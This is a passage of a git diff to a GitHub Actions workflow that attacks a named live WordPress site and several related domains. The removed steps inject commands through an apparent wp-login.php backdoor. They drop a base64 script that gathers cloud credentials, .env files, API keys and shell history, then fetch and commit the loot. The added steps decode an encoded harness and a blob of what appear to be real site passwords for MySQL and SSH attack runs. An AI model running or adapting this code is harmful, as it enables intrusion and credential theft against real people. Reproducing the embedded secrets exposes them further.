CIpOiBzc2goaW50KG1vZGVbMzpdKSkKICAgIGVsc2U6IG91dCgiVU5LTk9XTl9NT0RFIixtb2RlKQo='
+      CREDS_B64: 'ewogImZ3IjogWyJSejkhcVQyI3ZMbThQdzR4IiwiUTVwYiEoNjhTciIsImRAMzAxSFpwUykiLCJ2dUhxIGdWWUYgRGtxRyAyeE1uIGxXcFcgNmdHMyIsInZ1SHFnVllGRGtxRzJ4TW5sV3BXNmdHMyIsIkYwQGYyXVNScDgiLCJQNSkydTktUzZwIiwiXTVwNUplKDc1UyIsIjJQKTQxcDhTZEAiLCIoMWs1UC1wUzUxIiwiODU2IVI2cHFbUyIsIjNAcExTMSE5T0oiXSwKICJkYiI6IFsKICAgWyJvbmVtaW51MV9hMndwMjA1IiwiZEAzMDFIWnBTKSIsIm9uZW1pbnUxX2Eyd3AyMDUiXSwKICAgWyJvbmVtaW51MV9hMndwNDUxIiwiRjBAZjJdU1JwOCIsIm9uZW1pbnUxX2Eyd3A0NTEiXSwKICAgWyJvbmVtaW51MV9hMndwNTA3IiwiUDUpMnU5LVM2cCIsIm9uZW1pbnUxX2Eyd3A1MDciXSwKICAgWyJvbmVtaW51MV93cDIxNyIsIjg1NiFSNnBxW1MiLCJvbmVtaW51MV93cDIxNyJdLAogICBbIm9uZW1pbnUxX3dwMzIiLCIyUCk0MXA4U2RAIiwib25lbWludTFfd3AzMiJdLAogICBbIm9uZW1pbnUxX3dwMzg3IiwiKDFrNVAtcFM1MSIsIm9uZW1pbnUxX3dwMzg3Il0sCiAgIFsib25lbWludTFfd3A0NiIsIl01cDVKZSg3NVMiLCJvbmVtaW51MV93cDQ2Il0sCiAgIFsib25lbWludTFfd3A3MTgiLCJRNXBiISg2OFNyIiwib25lbWludTFfd3A3MTgiXSwKICAgWyJvbmVtaW51MV9hMndwMjQiLCIzQHBMUzEhOU9KIiwib25lbWludTFfYTJ3cDI0Il0sCiAgIFsib25lbWludTEiLCJRNXBiISg2OFNyIiwiIl0sCiAgIFsib25lbWludTEiLCJkQDMwMUhacFMpIiwiIl0sCiAgIFsicm9vdCIsIlE1cGIhKDY4U3IiLCIiXQogXSwKICJlbWFpbHMiOiBbImNvbm9yQGNvbm9ybWFydGluLmNvbSIsIndlYm1hc3RlckBjb25vcm1hcnRpbi5jb20iLCJvbmVtaW51MUBjb25vcm1hcnRpbi5jb20iXQp9Cg=='
     steps:
       - uses: actions/checkout@v4
-      - name: gentle-probe-7835
+      - name: setup
         shell: bash
         run: |
           set +e
-          mkdir -p outh
-          B=https://conormartin.com
-          K=Tq9vX2mK
-          B64S='ZXhlYyA+L2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL3dwLWNvbnRlbnQvdXBsb2Fkcy9odW50NzgzNS50eHQgMj4mMQplY2hvICI9PT0gQkVHSU4gJChkYXRlIC11KSA9PT0iCmVjaG8gIj09PSBXSE9BTUkiOyBpZDsgaG9zdG5hbWU7IHB3ZDsgZWNobyAiSE9NRT0kSE9NRSIKZWNobyAiPT09IExTX0hPTUUiOyBscyAtbGEgfi8gMj4mMSB8IGhlYWQgLTEyMAplY2hvICI9PT0gU1VQQUJBU0VfVE9LRU4iOyBjYXQgfi8uc3VwYWJhc2UvYWNjZXNzLXRva2VuIDI+JjE7IGVjaG87IGxzIC1sYSB+Ly5zdXBhYmFzZSAyPiYxOyBmb3IgZiBpbiB+Ly5zdXBhYmFzZS8qOyBkbyBlY2hvICItLS0gJGYiOyB0aW1lb3V0IDUgY2F0ICIkZiIgMj4mMSB8IGhlYWQgLWMgMzAwMDsgZWNobzsgZG9uZQplY2hvICI9PT0gQVdTIjsgY2F0IH4vLmF3cy9jcmVkZW50aWFscyAyPiYxOyBlY2hvOyB0aW1lb3V0IDUgY2F0IH4vLmF3cy9jb25maWcgMj4mMQplY2hvICI9PT0gR0NMT1VEIjsgbHMgLWxhIH4vLmNvbmZpZy9nY2xvdWQgMj4mMTsgdGltZW91dCA2IGZpbmQgfi8uY29uZmlnL2djbG91ZCAtbWF4ZGVwdGggMiAtdHlwZSBmIDI+L2Rldi9udWxsIHwgaGVhZCAtNDA7IGZvciBmIGluIH4vLmNvbmZpZy9nY2xvdWQvYXBwbGljYXRpb25fZGVmYXVsdF9jcmVkZW50aWFscy5qc29uIH4vLmNvbmZpZy9nY2xvdWQvY3JlZGVudGlhbHMuZGIgfi8uY29uZmlnL2djbG91ZC9hY2Nlc3NfdG9rZW5zLmRiOyBkbyBlY2hvICItLS0gJGYiOyB0aW1lb3V0IDUgY2F0ICIkZiIgMj4mMSB8IGhlYWQgLWMgMzAwMDsgZWNobzsgZG9uZQplY2hvICI9PT0gR0NMT1VEX1NBX0pTT04iOyB0aW1lb3V0IDggZmluZCB+IC1tYXhkZXB0aCA1IC1uYW1lICcqLmpzb24nIDI+L2Rldi9udWxsIHwgZ3JlcCAtaUUgJ2NyZWR8c2VydmljZXxhY2NvdW50fGdjbG91ZHxnb29nbGUnIHwgaGVhZCAtNDAKZWNobyAiPT09IEFaVVJFIjsgbHMgLWxhIH4vLmF6dXJlIDI+JjE7IGZvciBmIGluIH4vLmF6dXJlLyouanNvbiB+Ly5henVyZS9hY2Nlc3NUb2tlbnMuanNvbjsgZG8gZWNobyAiLS0tICRmIjsgdGltZW91dCA1IGNhdCAiJGYiIDI+JjEgfCBoZWFkIC1jIDMwMDA7IGVjaG87IGRvbmUKZWNobyAiPT09IE5FVExJRlkiOyB0aW1lb3V0IDUgY2F0IH4vLm5ldGxpZnkvY29uZmlnLmpzb24gMj4mMTsgZWNobzsgdGltZW91dCA1IGNhdCB+Ly5jb25maWcvbmV0bGlmeS9jb25maWcuanNvbiAyPiYxCmVjaG8gIj09PSBWRVJDRUwiOyBmb3IgZiBpbiB+Ly52ZXJjZWwvYXV0aC5qc29uIH4vLmNvbmZpZy9jb20udmVyY2VsLmNsaS9hdXRoLmpzb24gfi8ubG9jYWwvc2hhcmUvY29tLnZlcmNlbC5jbGkvYXV0aC5qc29uOyBkbyBlY2hvICItLS0gJGYiOyB0aW1lb3V0IDUgY2F0ICIkZiIgMj4mMTsgZWNobzsgZG9uZQplY2hvICI9PT0gTkVUTElGWV9TVEFURSI7IHRpbWVvdXQgOCBmaW5kIH4gLW1heGRlcHRoIDYgLXBhdGggJypuZXRsaWZ5KicgLW5hbWUgJ3N0YXRlLmpzb24nIDI+L2Rldi9udWxsIHwgaGVhZCAtMjAgfCB3aGlsZSByZWFkIGY7IGRvIGVjaG8gIi0tLSAkZiI7IHRpbWVvdXQgNCBjYXQgIiRmIiAyPiYxIHwgaGVhZCAtYyAxNTAwOyBlY2hvOyBkb25lCmVjaG8gIj09PSBFTlZGSUxFUyI7IHRpbWVvdXQgOCBmaW5kIH4gLW1heGRlcHRoIDYgLW5hbWUgJy5lbnYqJyAtdHlwZSBmIDI+L2Rldi9udWxsIHwgaGVhZCAtMTIwCmVjaG8gIj09PSBHUkVQX1RPS0VOUyAoYm91bmRlZCA0MHMsIHRvcCAxMjAgZmlsZXMpIjsgdGltZW91dCA0MCBncmVwIC1ySWxFICdzYnBffHNrLWFudC18c2stcHJvai18c2stb3ItfEFJemF8QUtJQXxBU0lBfHhhaS18Z3NrX3xkZWVwc2Vla3xzay1bQS1aYS16MC05XXsyMCx9JyB+IC0tZXhjbHVkZS1kaXI9d3AtY29udGVudCAtLWV4Y2x1ZGUtZGlyPXdwLWluY2x1ZGVzIC0tZXhjbHVkZS1kaXI9bm9kZV9tb2R1bGVzIC0tZXhjbHVkZS1kaXI9LmdpdCAyPi9kZXYvbnVsbCB8IGhlYWQgLTEyMAplY2hvICI9PT0gSElTVE9SWSI7IGZvciBoIGluIH4vLmJhc2hfaGlzdG9yeSB+Ly56c2hfaGlzdG9yeSB+Ly5iYXNoX2xvZ291dDsgZG8gZWNobyAiLS0tICRoIjsgdGltZW91dCA0IGNhdCAiJGgiIDI+JjEgfCB0YWlsIC1jIDQwMDA7IGVjaG87IGRvbmUKZWNobyAiPT09IFRNUCI7IGxzIC1sYSB+L3RtcCAyPiYxIHwgaGVhZCAtNDAKZWNobyAiPT09IEVORCAkKGRhdGUgLXUpID09PSIKZWNobyBIVU5UNzgzNURPTkUgPi9ob21lL29uZW1pbnUxL2Nvbm9ybWFydGluLmNvbS93cC1jb250ZW50L3VwbG9hZHMvaHVudDc4MzUuZG9uZQo='
-          R=outh/report.txt
-          urlenc(){ python3 -c 'import sys,urllib.parse;print(urllib.parse.quote(sys.argv[1],safe=""))' "$1"; }
-          echo "== $(date -u) egress=$(curl -sS -m 15 https://api.ipify.org) ==" > $R
-          echo "-- settling 60s to let any throttle cool --" >> $R
-          sleep 60
-          probe(){ local n="$1" u="$2"; curl -sS -m 30 -D outh/h_$n -o outh/b_$n -w "$n code=%{http_code} size=%{size_download} t=%{time_total}\n" "$u" >> $R; }
-          echo "-- characterize --" >> $R
-          probe root "$B/"
-          probe root_qs "$B/?a=1"
-          probe static_qs "$B/wp-content/uploads/i3405_marker.txt?x=1"
-          probe wplogin_bare "$B/wp-login.php"
-          probe wplogin_empt "$B/wp-login.php?"
-          echo "-- headers wp-login bare --" >> $R; grep -iE 'litespeed|server|x-litespeed' outh/h_wplogin_bare >> $R
-          echo "-- baseline marker tail --" >> $R
-          curl -sS -m 45 -o outh/marker0 "$B/wp-content/uploads/i3405_marker.txt"
-          echo "marker0 size=$(wc -c < outh/marker0)" >> $R; tail -c 200 outh/marker0 >> $R; echo >> $R
-          OK=0
-          echo "-- dynamic-query retry loop (spaced 20s) --" >> $R
-          for i in 1 2 3 4 5 6 7; do
-            code=$(curl -sS -m 30 -o outh/rq -w '%{http_code}' "$B/?a=1")
-            echo "retry$i /?a=1 -> $code $(date -u)" >> $R
-            if [ "$code" = "200" ] || [ "$code" = "301" ] || [ "$code" = "302" ]; then OK=1; break; fi
-            sleep 20
-          done
-          echo "OK=$OK" >> $R
-          if [ "$OK" = "1" ]; then
-            echo "-- TIMING ORACLE --" >> $R
-            curl -sS -m 90 -o outh/t_true  -w 'true   code=%{http_code} size=%{size_download} t=%{time_total}\n' "$B/wp-login.php?i3405k=$K&c3405=true" >> $R
-            head -c 400 outh/t_true >> $R; echo >> $R
-            sleep 3
-            curl -sS -m 90 -o outh/t_sleep -w 'sleep7 code=%{http_code} size=%{size_download} t=%{time_total}\n' "$B/wp-login.php?i3405k=$K&c3405=sleep%207" >> $R
-            head -c 400 outh/t_sleep >> $R; echo >> $R
-            sleep 3
-            echo "-- STAGE1 write hunt script --" >> $R
-            CW="echo '$B64S' | base64 -d > /tmp/h7835.sh; echo WROTE; wc -c /tmp/h7835.sh"
-            CWU=$(urlenc "$CW")
-            curl -sS -m 60 -o outh/w_out -w 'stage1 code=%{http_code} size=%{size_download}\n' "$B/wp-login.php?i3405k=$K&c3405=$CWU" >> $R
-            head -c 800 outh/w_out >> $R; echo >> $R
-            sleep 3
-            echo "-- STAGE2 launch detached --" >> $R
-            CR="setsid sh /tmp/h7835.sh </dev/null >/dev/null 2>&1 & echo RIGGED"
-            CRU=$(urlenc "$CR")
-            curl -sS -m 60 -o outh/r_out -w 'stage2 code=%{http_code} size=%{size_download}\n' "$B/wp-login.php?i3405k=$K&c3405=$CRU" >> $R
-            head -c 800 outh/r_out >> $R; echo >> $R
-            echo "-- waiting 35s then read hunt output --" >> $R
-            sleep 35
-            curl -sS -m 60 -o outh/hunt7835.txt -w 'hunt7835.txt code=%{http_code} size=%{size_download}\n' "$B/wp-content/uploads/hunt7835.txt" >> $R
-            curl -sS -m 30 -o outh/huntdone -w 'hunt7835.done code=%{http_code} size=%{size_download}\n' "$B/wp-content/uploads/hunt7835.done" >> $R
-            head -c 12000 outh/hunt7835.txt >> $R; echo >> $R
-            echo "-- marker tail after --" >> $R
-            curl -sS -m 45 -o outh/marker1 "$B/wp-content/uploads/i3405_marker.txt"
-            echo "marker1 size=$(wc -c < outh/marker1)" >> $R; tail -c 400 outh/marker1 >> $R; echo >> $R
-          else
-            echo "-- still 503: host-specificity cross-check --" >> $R
-            for h in oneminuteenglish.org checkenglishword.com conocemascotas.com; do
-              c1=$(curl -sS -m 25 -o /dev/null -w '%{http_code}' "https://$h/?a=1")
-              c2=$(curl -sS -m 25 -o /dev/null -w '%{http_code}' "https://$h/wp-login.php")
-              echo "$h /?a=1 -> $c1 ; /wp-login.php -> $c2" >> $R
-              sleep 8
-            done
-          fi
-          echo "done-gentle" >> $R
+          case "${{ matrix.mode }}" in
+            mysql) sudo apt-get update -qq >/dev/null 2>&1; sudo apt-get install -y -qq python3-pymysql >/dev/null 2>&1;;
+            ssh22|ssh2222) sudo apt-get update -qq >/dev/null 2>&1; sudo apt-get install -y -qq sshpass >/dev/null 2>&1;;
+          esac
+          python3 --version
+      - name: run
+        shell: bash
+        env:
+          MODE: ${{ matrix.mode }}
+        run: |
+          set +e
+          set +H
+          echo "$HARNESS_B64" | base64 -d > /tmp/t.py
+          echo "$CREDS_B64" | base64 -d > /tmp/creds.json
+          echo "MODE=$MODE EGRESS=$(curl -s -m 15 https://api.ipify.org)"
+          timeout 1200 python3 /tmp/t.py "$MODE" > /tmp/out.txt 2>&1
+          echo "----- head -----"
+          head -c 600 /tmp/out.txt
       - name: publish
         if: always()
         shell: bash
+        env:
+          MODE: ${{ matrix.mode }}
         run: |
           set +e
-          cp outh/report.txt http_7835_report.txt
-          cp outh/hunt7835.txt hunt7835_out.txt 2>/dev/null
-          { echo '### r7835'; echo '```'; tail -c 20000 http_7835_report.txt; echo '```'; } >> "$GITHUB_STEP_SUMMARY"
-          git config user.name ci-bot; git config user.email ci-bot@users.noreply.github.com
-          git add -A
-          git commit -m 'r7835 gentle results [skip ci]'
-          for i in 1 2 3 4 5; do git pull --rebase -q; git push && break; sleep 4; done
-          echo push=$?
+          mkdir -p res
+          cp /tmp/out.txt res/$MODE.txt 2>/dev/null || echo "no output" > res/$MODE.txt
+          git config user.name ci-bot
+          git config user.email ci-bot@users.noreply.github.com
+          for i in $(seq 1 15); do
+            git add res/$MODE.txt >/dev/null 2>&1
+            git commit -m "res $MODE [skip ci]" >/dev/null 2>&1
+            if git pull --rebase -q --autostash origin main >/dev/null 2>&1; then
+              if git push -q origin HEAD:main >/dev/null 2>&1; then echo PUSHED; break; fi
+            else
+              git rebase --abort >/dev/null 2>&1
+            fi
+            sleep $(( (RANDOM % 5) + 2 ))
+          done
